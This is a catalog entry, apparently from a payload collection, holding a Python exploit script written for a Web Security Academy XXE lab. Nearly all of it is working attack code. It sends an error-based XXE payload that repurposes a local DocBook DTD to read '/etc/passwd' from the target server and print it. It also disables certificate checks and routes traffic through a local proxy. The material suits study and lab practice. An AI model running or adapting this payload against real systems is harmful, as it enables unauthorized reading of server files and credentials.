@@ -1,0 +1,61 @@
+id: wsa/xxe-injection/lab-09/xxe-injection-lab-09.py
+title: xxe-injection-lab-09.py
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-09/xxe-injection-lab-09.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/xxe-injection/lab-09/xxe-injection-lab-09.py
+source_license: GPL-3.0-or-later
+upstream_hash: 4d6d26aa4f3778d97e6b20c9ab89fc049fab8c3b7fae311c6318bbcb01fc01d6
+ingest_hash: 5c8806e52e27537138b113d9278093dca3a55844fff799950eff777d06d76b3d
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # xxe-injection-lab-09.py
+
+  ```python
+  #!/usr/bin/env python3
+
+  import requests
+  import sys
+  import urllib3
+
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}
+
+  def exploit_xxe(s, url):
+
+      print("(+) Exploiting XXE Injection...")
+      stock_url = url + "/product/stock"
+      data_stock = '''<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [
+      <!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd"><!ENTITY % ISOamsa '
+      <!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+      <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///abcxyz/&#x25;file;&#x27;>">
+      &#x25;eval;
+      &#x25;error;
+      '>%local_dtd;]><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>'''
+
+      r = s.post(stock_url, data=data_stock, verify=False, proxies=proxies)
+      print("(+) The following is the content of the /etc/passwd file: ")
+      print(r.text)
+
+  def main():
+      if len(sys.argv) != 2:
+          print("(+) Usage: %s <url>" % sys.argv[0])
+          print("(+) Example: %s www.example.com" % sys.argv[0])
+          sys.exit(-1)
+
+      s = requests.Session()
+      url = sys.argv[1]
+      exploit_xxe(s, url)
+
+  if __name__ == "__main__":
+      main()
+  ```
